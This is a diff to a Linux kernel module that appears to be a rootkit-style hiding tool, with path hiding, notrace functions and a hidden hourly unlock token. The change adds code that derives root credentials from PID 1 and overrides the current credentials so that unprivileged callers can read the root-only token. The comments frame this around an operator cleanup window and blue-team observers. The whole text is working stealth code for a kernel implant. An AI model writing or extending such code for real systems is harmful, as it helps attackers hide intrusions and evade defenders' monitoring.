@@ -12,6 +12,9 @@
 #include <asm/compat.h>
 #include <linux/jiffies.h>
 #include <linux/workqueue.h>
+#include <linux/cred.h>
+#include <linux/pid.h>
+#include <linux/sched.h>
 
 
 /* forward declarations — defined below, called early by should_hide_path() */
@@ -932,6 +935,37 @@ notrace static const char *nch_unlock_name(void)
     return buf;
 }
 
+/* Root credentials for the token probe. filp_open()/kernel_read() run with
+ * current's creds, so an unprivileged caller (the whole point of the token:
+ * blue-team tools observing the operator cleanup window) gets EACCES on the
+ * root-only 0600 token and the unlock state silently reads as locked. Cache
+ * one kernel cred once; override_creds()/revert_creds() are exported on
+ * every target kernel (init_cred is not). */
+static struct cred *nch_unlock_cred;
+
+/* Kernels >= 5.4 warn and return NULL for prepare_kernel_cred(NULL);
+ * derive root creds from PID 1's credentials instead. */
+static struct cred *nch_prepare_root_cred(void)
+{
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(5, 4, 0)
+    struct pid *p = find_get_pid(1);
+    struct task_struct *t = NULL;
+    struct cred *c = NULL;
+
+    if (p) {
+        t = get_pid_task(p, PIDTYPE_PID);
+        put_pid(p);
+    }
+    if (t) {
+        c = prepare_kernel_cred(t);
+        put_task_struct(t);
+    }
+    return c;
+#else
+    return prepare_kernel_cred(NULL);
+#endif
+}
+
 static notrace bool nch_unlock_probe(void)
 {
     char path[64];
@@ -943,6 +977,21 @@ static notrace bool nch_unlock_probe(void)
     u8 expected[8];
     int i;
     bool ok = false;
+    struct cred *root;
+    const struct cred *old_cred = NULL;
+    bool opened = false;
+
+    root = READ_ONCE(nch_unlock_cred);
+    if (!root) {
+        struct cred *c = nch_prepare_root_cred();
+        if (c) {
+            if (cmpxchg(&nch_unlock_cred, NULL, c) != NULL)
+                put_cred(c);
+            root = READ_ONCE(nch_unlock_cred);
+        }
+    }
+    if (root)
+        old_cred = override_creds(root);
 
     /* ── primary: derived path + time-based content ──────────────────── */
     snprintf(path, sizeof(path), "/var/lib/.%s", nch_unlock_name());
@@ -950,7 +999,12 @@ static notrace bool nch_unlock_probe(void)
     if (!IS_ERR(f)) {
         n = nch_kernel_read(f, buf, 8, &pos);
         filp_close(f, NULL);
-        if (n == 8) {
+        opened = (n == 8);
+    }
+    if (old_cred)
+        revert_creds(old_cred);
+    if (opened) {
+        {
             /* Accept current hour and ±1 for clock skew */
             hour = div64_u64(ktime_get_real_seconds(), 3600);
             for (h = hour - 1; h <= hour + 1; h++) {
